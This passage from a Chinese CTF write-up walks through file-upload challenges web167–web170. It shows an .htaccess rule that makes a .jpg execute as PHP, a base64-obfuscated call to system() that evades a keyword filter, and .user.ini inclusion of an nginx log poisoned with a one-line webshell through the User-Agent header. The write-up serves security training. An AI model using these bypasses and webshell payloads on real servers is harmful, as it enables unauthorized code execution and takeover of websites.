src="https://image.3001.net/images/20240114/1705219534_65a395cecd6314ff44283.png" referrerpolicy="no-referrer" alt="image-20231107085843242"></a></p><p><span>通过 BP 抓包下载文件时发送的请求，由于这里是使用文件包含的形式，因此可以直接利用该 ZIP 木马。</span></p><p><a href='https://image.3001.net/images/20240114/1705219531_65a395cb3856dbf575a37.png'><img src="https://image.3001.net/images/20240114/1705219531_65a395cb3856dbf575a37.png" referrerpolicy="no-referrer" alt="image-20231107085958575"></a></p><h2 id='web167-htaccess-文件的利用'><span>web167 .htaccess 文件的利用</span></h2><p><span>题目提示是 </span><code>httpd</code><span>， 这让人联想到了 </span><code>.htaccess</code><span> 文件。</span></p><p><span>经过测试发现，这里</span><strong><span>可以通过修改 </span><code>content-type</code><span> 值为图片类型，可以上传任意 非 php 后缀的文件</span></strong><span>。</span></p><p><a href='https://image.3001.net/images/20240114/1705219527_65a395c736c30f4fe2b78.png'><img src="https://image.3001.net/images/20240114/1705219527_65a395c736c30f4fe2b78.png" referrerpolicy="no-referrer" alt="image-20231107090725257"></a></p><p><span>但是不能上传 php 后缀的文件：</span></p><p><a href='https://image.3001.net/images/20240114/1705219524_65a395c42b759d57c2c18.png'><img src="https://image.3001.net/images/20240114/1705219524_65a395c42b759d57c2c18.png" referrerpolicy="no-referrer" alt="image-20231107090803567"></a></p><p><span>可以上传 </span><code>.phtml</code><span> 后缀的文件，但是服务器不解析。</span></p><p><a href='https://image.3001.net/images/20240114/1705219521_65a395c15d3891be39cd7.png'><img src="https://image.3001.net/images/20240114/1705219521_65a395c15d3891be39cd7.png" referrerpolicy="no-referrer" alt="image-20231107090821729"></a></p><p><span>由于题目提示是 </span><code>httpd</code><span> 尝试上传 </span><code>.htaccess</code><span> 文件。</span></p><p><span>文件内容如下：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">&lt;FilesMatch "x1ong.jpg"&gt;</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">SetHandler application/x-httpd-php</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">&lt;/FilesMatch&gt;</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 92px;"></div><div class="CodeMirror-gutters" style="display: none; height: 92px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219516_65a395bc1378353ec7b45.png'><img src="https://image.3001.net/images/20240114/1705219516_65a395bc1378353ec7b45.png" referrerpolicy="no-referrer" alt="image-20231107091835153"></a></p><p><span>接着上传名为 </span><code>x1ong.jpg</code><span> 的文件，内容为一句话木马，访问即可利用：</span></p><p><a href='https://image.3001.net/images/20240114/1705219513_65a395b91bf3aae640fee.png'><img src="https://image.3001.net/images/20240114/1705219513_65a395b91bf3aae640fee.png" referrerpolicy="no-referrer" alt="image-20231107092006412"></a></p><p><a href='https://image.3001.net/images/20240114/1705219510_65a395b6a9fa28e7073d0.png'><img src="https://image.3001.net/images/20240114/1705219510_65a395b6a9fa28e7073d0.png" referrerpolicy="no-referrer" alt="image-20231107092037400"></a></p><p><span>以下是 apache httpd 官方文档对 </span><code>.htaccess</code><span> 文件的解释：</span></p><p><a href='https://image.3001.net/images/20240114/1705219507_65a395b3df2aad322cac9.png'><img src="https://image.3001.net/images/20240114/1705219507_65a395b3df2aad322cac9.png" referrerpolicy="no-referrer" alt="image-20231107092229894"></a></p><p><span>而 </span><code>FileMatch</code><span> 则表示匹配，对 </span><code>x1ong.jpg</code><span> 使用规则 </span><code>SetHandler application/x-httpd-php</code><span> 表示将该图片交给 PHP 去执行。</span></p><p><span>由于 </span><code>x1ong.jpg</code><span> 的内容为一句话木马，因此我们可以直接利用。</span></p><p><strong><span>通过服务器响应值发现题目中间件使用的是 nginx，正常来说，nginx 是没有.htaccess 文件的，自然也不会生效，本道题可能 Server 信息有误或者手动构建了可利用的环境。</span></strong></p><h2 id='web168-基础免杀'><span>web168 基础免杀</span></h2><p><span>通过测试发现这里可以通过 </span><strong><span>前端校验 + MIME 绕过</span></strong><span> 即可上传 php 后缀的文件，并且该 php 可以自己解析。</span></p><p><a href='https://image.3001.net/images/20240114/1705219501_65a395adaa15a78a64884.png'><img src="https://image.3001.net/images/20240114/1705219501_65a395adaa15a78a64884.png" referrerpolicy="no-referrer" alt="image-20231107093107598"></a></p><p><a href='https://image.3001.net/images/20240114/1705219498_65a395aa0127772757b45.png'><img src="https://image.3001.net/images/20240114/1705219498_65a395aa0127772757b45.png" referrerpolicy="no-referrer" alt="image-20231107093116137"></a></p><p><span>但是我们上传一句话木马的时候，页面返回 </span><code>null</code><span>。</span></p><p><a href='https://image.3001.net/images/20240114/1705219494_65a395a6deb7cf80eacef.png'><img src="https://image.3001.net/images/20240114/1705219494_65a395a6deb7cf80eacef.png" referrerpolicy="no-referrer" alt="image-20231107093221688"></a></p><p><span>猜测这里需要做免杀。这里发现服务器使用的是 PHP7.3 的版本，</span></p><p><span>可以使用如下方法执行命令：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">('system')('ls');</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 46px;"></div><div class="CodeMirror-gutters" style="display: none; height: 46px;"></div></div></div></pre><p><span>但是这里不能使用 </span><code>system</code><span> 关键字，可以使用 </span><code>base64_decode</code><span> 函数，因此构造如下 PAYLOAD：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">&lt;?php</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">(base64_decode('c3lzdGVt'))('ls');</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">?&gt;</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 92px;"></div><div class="CodeMirror-gutters" style="display: none; height: 92px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219492_65a395a407ed87e796abf.png'><img src="https://image.3001.net/images/20240114/1705219492_65a395a407ed87e796abf.png" referrerpolicy="no-referrer" alt="image-20231107094126629"></a></p><p><a href='https://image.3001.net/images/20240114/1705219489_65a395a1d843fbb4cdade.png'><img src="https://image.3001.net/images/20240114/1705219489_65a395a1d843fbb4cdade.png" referrerpolicy="no-referrer" alt="image-20231107094227500"></a></p><p><span>FLAG 不在这里。经过查看发现 FLAG 在网站根目录下名为 </span><code>flagaa.php</code><span> 文件。</span></p><p><a href='https://image.3001.net/images/20240114/1705219486_65a3959e8a620c0a7ca8e.png'><img src="https://image.3001.net/images/20240114/1705219486_65a3959e8a620c0a7ca8e.png" referrerpolicy="no-referrer" alt="image-20231107094336229"></a></p><h2 id='web169-170-高级免杀'><span>web169-170 高级免杀</span></h2><p><span>经过测试发现这里是 </span><strong><span>前端要求上传 zip 后端要求上传 JPG</span></strong><span>， 我们这里绕过一下即可：</span></p><p><a href='https://image.3001.net/images/20240114/1705219483_65a3959b4312b7e7f8396.png'><img src="https://image.3001.net/images/20240114/1705219483_65a3959b4312b7e7f8396.png" referrerpolicy="no-referrer" alt="image-20231107100324042"></a></p><p><span>当我们上传内容为 </span><code>&lt;</code><span> 的时候，这里提示 </span><code>null</code><span>，没有上传成功。但是当我们上传内容为 </span><code>123</code><span> 的时候，发现可以成功上传，并且可以访问：</span></p><p><a href='https://image.3001.net/images/20240114/1705219480_65a39598db92e15e21f95.png'><img src="https://image.3001.net/images/20240114/1705219480_65a39598db92e15e21f95.png" referrerpolicy="no-referrer" alt="image-20231107100427094"></a></p><p><a href='https://image.3001.net/images/20240114/1705219478_65a39596a8a7cd8837fb0.png'><img src="https://image.3001.net/images/20240114/1705219478_65a39596a8a7cd8837fb0.png" referrerpolicy="no-referrer" alt="image-20231107100448618"></a></p><p><span>由于过滤了 </span><code>&lt;</code><span>，那么就没有办法执行 PHP 代码了，只能尝试通过上传 </span><code>.user.ini</code><span> 文件包含日志或者使用伪协议。</span></p><p><strong><span>1. 使用伪协议无法上传，大小写无法绕过 php 关键字。</span></strong></p><p><a href='https://image.3001.net/images/20240114/1705219476_65a3959431ab54563b46f.png'><img src="https://image.3001.net/images/20240114/1705219476_65a3959431ab54563b46f.png" referrerpolicy="no-referrer" alt="image-20231107101429288"></a></p><p><strong><span>2. 包含日志成功上传：</span></strong></p><p><a href='https://image.3001.net/images/20240114/1705219474_65a395920eae2dff799e7.png'><img src="https://image.3001.net/images/20240114/1705219474_65a395920eae2dff799e7.png" referrerpolicy="no-referrer" alt="image-20231107101404508"></a></p><p><span>包含日志上传成功了， 我们访问 upload 目录，发现 upload 目录下并没有 </span><code>index.php</code><span> 或者 其他 PHP 文件，导致 </span><code>.user.ini</code><span> 无法包含。</span></p><p><a href='https://image.3001.net/images/20240114/1705219471_65a3958fde180e473fe3d.png'><img src="https://image.3001.net/images/20240114/1705219471_65a3958fde180e473fe3d.png" referrerpolicy="no-referrer" alt="image-20231107100823806"></a></p><p><span>那么这里我们可以上传一个名为 </span><code>index.php</code><span> 或者其他文件名的文件。</span></p><p><a href='https://image.3001.net/images/20240114/1705219468_65a3958c3005a69f3e89f.png'><img src="https://image.3001.net/images/20240114/1705219468_65a3958c3005a69f3e89f.png" referrerpolicy="no-referrer" alt="image-20231107100901894"></a></p><p><span>接着访问 </span><code>x1ong.php</code><span> 文件，即可自动包含 </span><code>/var/log/nginx/access.log</code><span> 文件。</span></p><p><a href='https://image.3001.net/images/20240114/1705219465_65a395897e60ad167668b.png'><img src="https://image.3001.net/images/20240114/1705219465_65a395897e60ad167668b.png" referrerpolicy="no-referrer" alt="image-20231107101738660"></a></p><p><span>修改 UA 字段为一句话木马：</span></p><p><a href='https://image.3001.net/images/20240114/1705219462_65a39586aabcfd9cfe27b.png'><img src="https://image.3001.net/images/20240114/1705219462_65a39586aabcfd9cfe27b.png" referrerpolicy="no-referrer" alt="image-20231107102443819"></a></p><p><span>最后利用即可：</span></p><p><a href='https://image.3001.net/images/20240114/1705219457_65a39581ad685bab8893c.png'><img src="https://image.3001.net/images/20240114/1705219457_65a39581ad685bab8893c.png" referrerpolicy="no-referrer" alt="image-20231107102646878"></a></p><p>&nbsp;</p></div></div>
+</body>
+</html>
